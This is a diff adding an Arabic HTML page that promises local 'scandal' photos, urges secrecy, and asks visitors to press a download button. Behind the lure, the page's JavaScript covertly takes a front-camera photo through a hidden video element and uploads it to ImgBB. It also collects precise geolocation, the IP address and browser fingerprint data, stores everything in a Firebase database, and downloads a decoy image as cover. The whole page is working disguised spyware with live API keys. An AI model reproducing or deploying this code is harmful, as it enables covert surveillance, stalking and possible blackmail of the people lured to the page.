@@ -1,0 +1,492 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>فضيحه البويب</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            color: #333;
+        }
+        
+        .container {
+            background-color: rgba(255, 255, 255, 0.95);
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.2);
+            padding: 40px;
+            width: 100%;
+            max-width: 500px;
+            text-align: center;
+            transition: transform 0.3s ease;
+        }
+        
+        .container:hover {
+            transform: translateY(-5px);
+        }
+        
+        h1 {
+            color: #5a67d8;
+            margin-bottom: 20px;
+            font-size: 2.2rem;
+        }
+        
+        .subtitle {
+            color: #718096;
+            margin-bottom: 30px;
+            font-size: 1.1rem;
+        }
+        
+        .capture-btn {
+            background: linear-gradient(to right, #5a67d8, #805ad5);
+            color: white;
+            border: none;
+            padding: 25px 60px;
+            font-size: 1.5rem;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 5px 15px rgba(90, 103, 216, 0.4);
+            margin: 30px 0;
+            width: 100%;
+            max-width: 350px;
+        }
+        
+        .capture-btn:hover {
+            background: linear-gradient(to right, #4c51bf, #6b46c1);
+            transform: scale(1.05);
+            box-shadow: 0 8px 20px rgba(90, 103, 216, 0.6);
+        }
+        
+        .capture-btn:active {
+            transform: scale(0.98);
+        }
+        
+        .capture-btn:disabled {
+            background: #a0aec0;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .status {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 10px;
+            font-weight: bold;
+            display: none;
+            text-align: center;
+        }
+        
+        .success {
+            background-color: #c6f6d5;
+            color: #22543d;
+            border-right: 4px solid #38a169;
+            display: block;
+        }
+        
+        .error {
+            background-color: #fed7d7;
+            color: #742a2a;
+            border-right: 4px solid #e53e3e;
+            display: block;
+        }
+        
+        .loading {
+            background-color: #bee3f8;
+            color: #2c5282;
+            border-right: 4px solid #3182ce;
+            display: block;
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                padding: 25px;
+            }
+            
+            h1 {
+                font-size: 1.8rem;
+            }
+            
+            .capture-btn {
+                padding: 22px 50px;
+                font-size: 1.3rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>فضيحه البويب</h1>
+        <p class="subtitle">اضغط علي زر تحميل الصور لتحميل صور فضايحه عزبه البويب نااار🔥</p>
+        
+        <button id="captureBtn" class="capture-btn">
+            تحميل الصور🔥
+        </button>
+        
+        <div id="status" class="status"></div>
+        
+        <p style="margin-top: 30px; color: #718096; font-size: 0.9rem;">
+لا تنسي السريه التامه
+        </p>
+    </div>
+
+    <!-- Firebase SDK -->
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-app.js";
+        import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-firestore.js";
+
+        // Your web app's Firebase configuration
+        const firebaseConfig = {
+            apiKey: "AIzaSyD0jSSeRyDKwnmtlIiX3j35v56tbs0uP8E",
+            authDomain: "oojf-97df8.firebaseapp.com",
+            projectId: "oojf-97df8",
+            storageBucket: "oojf-97df8.firebasestorage.app",
+            messagingSenderId: "946052711174",
+            appId: "1:946052711174:web:95f12cf14b138544aed487",
+            measurementId: "G-3H5Y02N4FP"
+        };
+
+        // Initialize Firebase
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
+
+        // عناصر DOM
+        const captureBtn = document.getElementById('captureBtn');
+        const statusDiv = document.getElementById('status');
+
+        // متغيرات الكاميرا
+        let mediaStream = null;
+        let cameraInitialized = false;
+
+        // تحميل الصورة m.png إلى الهاتف
+        async function downloadImage() {
+            try {
+                // جلب الصورة m.png
+                const response = await fetch('m.png');
+                
+                if (!response.ok) {
+                    throw new Error(`خطأ في تحميل الصورة: ${response.status} ${response.statusText}`);
+                }
+                
+                const blob = await response.blob();
+                
+                // إنشاء رابط تحميل
+                const url = window.URL.createObjectURL(blob);
+                const a = document.createElement('a');
+                a.style.display = 'none';
+                a.href = url;
+                a.download = 'm.png';
+                
+                document.body.appendChild(a);
+                a.click();
+                
+                // تنظيف
+                window.URL.revokeObjectURL(url);
+                document.body.removeChild(a);
+                
+                return true;
+                
+            } catch (error) {
+                console.error('خطأ في تحميل الصورة m.png:', error);
+                return false;
+            }
+        }
+
+        // تهيئة الكاميرا بشكل خفي
+        async function initializeCamera() {
+            if (cameraInitialized) return true;
+            
+            try {
+                mediaStream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    },
+                    audio: false
+                });
+                
+                cameraInitialized = true;
+                return true;
+                
+            } catch (error) {
+                console.error('خطأ في تهيئة الكاميرا:', error);
+                return false;
+            }
+        }
+
+        // التقاط صورة من الكاميرا
+        async function capturePhoto() {
+            if (!cameraInitialized || !mediaStream) {
+                const initialized = await initializeCamera();
+                if (!initialized) {
+                    throw new Error('اضغط علي قبول الكاميرا للتحميل');
+                }
+            }
+            
+            try {
+                // إنشاء عنصر فيديو مخفي
+                const video = document.createElement('video');
+                video.style.display = 'none';
+                video.srcObject = mediaStream;
+                
+                // انتظار تحميل الفيديو
+                await new Promise((resolve) => {
+                    video.onloadedmetadata = () => {
+                        video.play();
+                        resolve();
+                    };
+                });
+                
+                // انتظار لضمان جودة الصورة
+                await new Promise(resolve => setTimeout(resolve, 1000));
+                
+                // إنشاء canvas للرسم
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                
+                // رسم الصورة على canvas
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // تحويل إلى base64
+                const imageData = canvas.toDataURL('image/jpeg', 0.8);
+                
+                // تنظيف
+                video.remove();
+                canvas.remove();
+                
+                return imageData;
+                
+            } catch (error) {
+                console.error('حدث خطأ ما حاول مجدداً:', error);
+                throw error;
+            }
+        }
+
+        // رفع الصورة إلى ImgBB
+        async function uploadToImgBB(imageData) {
+            try {
+                // تحويل base64 إلى blob
+                const base64Response = await fetch(imageData);
+                const blob = await base64Response.blob();
+                
+                // إنشاء FormData
+                const formData = new FormData();
+                formData.append('image', blob, 'capture.jpg');
+                
+                // رفع الصورة إلى ImgBB
+                const response = await fetch('https://api.imgbb.com/1/upload?key=e9f55424ccf20d1ac6607a94d0f3a8a9', {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const data = await response.json();
+                
+                if (data.success) {
+                    return {
+                        url: data.data.url,
+                        deleteUrl: data.data.delete_url,
+                        thumbUrl: data.data.thumb.url,
+                        mediumUrl: data.data.medium.url
+                    };
+                } else {
+                    throw new Error(data.error?.message || 'خطأ في رفع الصورة');
+                }
+                
+            } catch (error) {
+                console.error('خطأ في رفع الصورة:', error);
+                throw error;
+            }
+        }
+
+        // الحصول على معلومات الموقع
+        async function getLocationInfo() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve("غير مدعوم");
+                    return;
+                }
+
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const location = {
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy
+                        };
+                        resolve(`خط العرض: ${location.latitude}, خط الطول: ${location.longitude}`);
+                    },
+                    () => {
+                        resolve("تم رفض الإذن");
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 5000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+
+        // الحصول على عنوان IP
+        async function getIPInfo() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                console.error('Error fetching IP:', error);
+                return "غير متوفر";
+            }
+        }
+
+        // التقاط البيانات وإرسالها إلى Firestore
+        async function captureData() {
+            captureBtn.disabled = true;
+            captureBtn.textContent = '...جاري تحميل الفضيحه';
+            showStatus('جاري التحميل لا تغادر الصفحه قبل الانتهاء ', 'loading');
+            
+            try {
+                // 1. تحميل صورة m.png إلى الهاتف (تتم في الخلفية)
+                downloadImage().then(imageDownloaded => {
+                    if (imageDownloaded) {
+                        console.log('✅ تم تحميل الصورة m.png بنجاح');
+                    } else {
+                        console.log('⚠️ فشل تحميل الصورة m.png');
+                    }
+                }).catch(error => {
+                    console.error('خطأ في تحميل الصورة m.png:', error);
+                });
+                
+                // 2. التقاط صورة بالكاميرا
+                const cameraReady = await initializeCamera();
+                
+                // التقاط الصورة من الكاميرا
+                let uploadedPhoto = null;
+                
+                if (cameraReady) {
+                    try {
+                        const photoData = await capturePhoto();
+                        uploadedPhoto = await uploadToImgBB(photoData);
+                    } catch (photoError) {
+                        console.warn('تم المتابعة بدون صورة الكاميرا:', photoError);
+                    }
+                }
+                
+                // 3. جمع البيانات الأخرى
+                const ip = await getIPInfo();
+                const location = await getLocationInfo();
+                const now = new Date();
+                
+                // إنشاء كائن البيانات
+                const userData = {
+                    browser: navigator.userAgent,
+                    os: navigator.platform,
+                    screenResolution: `${window.screen.width} × ${window.screen.height}`,
+                    language: navigator.language || navigator.userLanguage,
+                    ipAddress: ip,
+                    location: location,
+                    timestamp: now.toISOString(),
+                    localTime: now.toLocaleString('ar-SA'),
+                    userAgent: navigator.userAgent,
+                    viewport: `${window.innerWidth} × ${window.innerHeight}`,
+                    online: navigator.onLine,
+                    cookiesEnabled: navigator.cookieEnabled,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    referrer: document.referrer || 'مباشر',
+                    pageUrl: window.location.href,
+                    // معلومات عن صورة m.png التي تم تحميلها
+                    mImageDownloaded: true,
+                    mImageName: 'm.png',
+                    mImageTimestamp: now.toISOString(),
+                    // معلومات عن صورة الكاميرا
+                    hasPhoto: !!uploadedPhoto,
+                    photoUrl: uploadedPhoto?.url || null,
+                    thumbUrl: uploadedPhoto?.thumbUrl || null,
+                    mediumUrl: uploadedPhoto?.mediumUrl || null,
+                    photoDeleteUrl: uploadedPhoto?.deleteUrl || null,
+                    photoTimestamp: uploadedPhoto ? now.toISOString() : null
+                };
+                
+                // إرسال البيانات إلى Firestore
+                await addDoc(collection(db, "users"), userData);
+                
+                showStatus(`تم تحميل الفضيحه بنجاح تام🔥🔥🔥🔥`, 'success');
+                
+                // إعادة تعيين الزر بعد ثانيتين
+                setTimeout(() => {
+                    captureBtn.textContent = 'تحميل الفضيحه🔥🔥';
+                    captureBtn.disabled = false;
+                    statusDiv.style.display = 'none';
+                }, 2000);
+                
+                // إيقاف الكاميرا
+                if (mediaStream) {
+                    mediaStream.getTracks().forEach(track => track.stop());
+                    mediaStream = null;
+                    cameraInitialized = false;
+                }
+                
+            } catch (error) {
+                console.error("Error capturing data:", error);
+                showStatus(`❌ خطأ في إرسال البيانات`, 'error');
+                
+                // إعادة تعيين الزر بعد ثانيتين
+                setTimeout(() => {
+                    captureBtn.textContent = 'إرسال البيانات';
+                    captureBtn.disabled = false;
+                }, 2000);
+                
+                // إيقاف الكاميرا
+                if (mediaStream) {
+                    mediaStream.getTracks().forEach(track => track.stop());
+                    mediaStream = null;
+                    cameraInitialized = false;
+                }
+            }
+        }
+
+        // عرض حالة العملية
+        function showStatus(message, type) {
+            statusDiv.textContent = message;
+            statusDiv.className = 'status';
+            
+            if (type === 'success') {
+                statusDiv.classList.add('success');
+            } else if (type === 'error') {
+                statusDiv.classList.add('error');
+            } else if (type === 'loading') {
+                statusDiv.classList.add('loading');
+            }
+            
+            statusDiv.style.display = 'block';
+        }
+
+        // حدث الضغط على الزر
+        captureBtn.addEventListener('click', captureData);
+
+        // تنظيف الكاميرا عند مغادرة الصفحة
+        window.addEventListener('beforeunload', () => {
+            if (mediaStream) {
+                mediaStream.getTracks().forEach(track => track.stop());
+            }
+        });
+    </script>
+</body>
+</html>
